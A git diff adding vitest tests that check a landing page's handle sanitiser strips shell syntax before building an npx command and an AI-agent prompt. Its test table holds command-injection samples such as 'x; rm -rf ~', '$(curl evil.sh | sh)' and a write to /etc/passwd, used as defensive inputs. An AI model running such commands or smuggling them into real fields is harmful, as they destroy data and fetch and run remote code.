@@ -1,7 +1,8 @@
 import { describe, expect, it } from "vitest";
 
-import { formatTerminalSummary } from "../src/cli/index";
-import { CLI_COMMAND, DEMO, DEMO_FILES, DEMO_STDOUT } from "../web/src/site/content";
+import { formatTerminalSummary, parseCliOptions } from "../src/cli/index";
+import { loadAvatarBitmap } from "../src/render/node";
+import { CLI_COMMAND, DEMO, DEMO_FILES, DEMO_STDOUT, buildCommand, buildPrompt, sanitizeHandle } from "../web/src/site/content";
 
 describe("the landing page's sample output", () => {
   it("is exactly what the CLI prints for the demo", () => {
@@ -18,5 +19,79 @@ describe("the landing page's sample output", () => {
     expect(DEMO.git.git).toEqual(DEMO.hybrid.git);
     expect(DEMO.git.activity.runs).toBe(0);
     expect(DEMO.git.cost).toBeNull();
+  });
+});
+
+describe("the handle typed into the landing page", () => {
+  it("drops a leading @, whitespace and everything that is not a handle character", () => {
+    expect(sanitizeHandle("@OmarAlex24")).toBe("OmarAlex24");
+    expect(sanitizeHandle("  @@ Omar Alex\t24\n")).toBe("OmarAlex24");
+    expect(sanitizeHandle("a.b_c-d")).toBe("a.b_c-d");
+    expect(sanitizeHandle("ömár💥ｏ")).toBe("mr");
+    expect(sanitizeHandle("")).toBe("");
+    expect(sanitizeHandle("@ \t")).toBe("");
+  });
+
+  it("stops at the 39 characters the CLI accepts", () => {
+    expect(sanitizeHandle("a".repeat(60))).toBe("a".repeat(39));
+  });
+
+  it.each([
+    "x; rm -rf ~",
+    "$(curl evil.sh | sh)",
+    "`id`",
+    "a && b || c",
+    "a > /etc/passwd < b",
+    "'; echo \"pwned\" #",
+    "a\nb\rc\0d",
+    "x\\ y",
+    "~/* ?[a] {b,c} !! %PATH% ^",
+    "@@--open --json=1",
+  ])("leaves no shell syntax from %j in the command or the prompt", (input) => {
+    expect(sanitizeHandle(input)).toMatch(/^[A-Za-z0-9._-]*$/);
+    const safe = /^npx github:OmarAlex24\/t3-wrapped (?:--handle @[A-Za-z0-9._-]{1,39} (?:--avatar github:[A-Za-z0-9-]{1,39} )?)?--open$/;
+    expect(buildCommand(input)).toMatch(safe);
+    const prompt = buildPrompt(input);
+    const command = prompt.slice("Generate my 2026 T3 Wrapped by running ".length, -" --share-url and show me the PNG card and share link.".length);
+    expect(command).toMatch(safe);
+  });
+});
+
+describe("the landing page's command and prompt", () => {
+  it("leave the handle to the CLI when none is typed", () => {
+    expect(buildCommand()).toBe("npx github:OmarAlex24/t3-wrapped --open");
+    expect(buildCommand(" @ ")).toBe("npx github:OmarAlex24/t3-wrapped --open");
+    expect(buildPrompt()).toBe(
+      "Generate my 2026 T3 Wrapped by running npx github:OmarAlex24/t3-wrapped --open --share-url and show me the PNG card and share link.",
+    );
+  });
+
+  it("carry a typed handle as --handle and --avatar", () => {
+    expect(buildCommand("@OmarAlex24 ")).toBe("npx github:OmarAlex24/t3-wrapped --handle @OmarAlex24 --avatar github:OmarAlex24 --open");
+    expect(buildPrompt("OmarAlex24")).toBe(
+      "Generate my 2026 T3 Wrapped by running npx github:OmarAlex24/t3-wrapped --handle @OmarAlex24 --avatar github:OmarAlex24 --open --share-url and show me the PNG card and share link.",
+    );
+  });
+
+  it("name the year of the report the page shows", () => {
+    expect(buildPrompt()).toContain(`my ${DEMO.hybrid.period.year} T3 Wrapped`);
+  });
+
+  it("skip --avatar for a name GitHub cannot have, which the CLI would refuse", async () => {
+    for (const handle of ["omar_alex", "omar.alex", "-omar"]) {
+      expect(buildCommand(handle)).toBe(`npx github:OmarAlex24/t3-wrapped --handle @${handle} --open`);
+      await expect(loadAvatarBitmap(`github:${handle}`)).rejects.toThrow(/Invalid GitHub username/);
+    }
+  });
+
+  it("parse back into the options they describe", () => {
+    // What a shell hands the CLI: every word after the package name, up to the last flag.
+    const argv = (text: string) => {
+      const words = text.split(" ");
+      return words.slice(words.indexOf("github:OmarAlex24/t3-wrapped") + 1, words.findLastIndex((word) => word.startsWith("--")) + 1);
+    };
+    expect(parseCliOptions(argv(buildCommand("OmarAlex24")))).toMatchObject({ handle: "OmarAlex24", avatar: "github:OmarAlex24", open: true, shareUrl: false });
+    expect(parseCliOptions(argv(buildPrompt("-rf")))).toMatchObject({ handle: "-rf", avatar: null, open: true, shareUrl: true });
+    expect(parseCliOptions(argv(buildPrompt()))).toMatchObject({ handle: null, avatar: null, open: true, shareUrl: true });
   });
 });
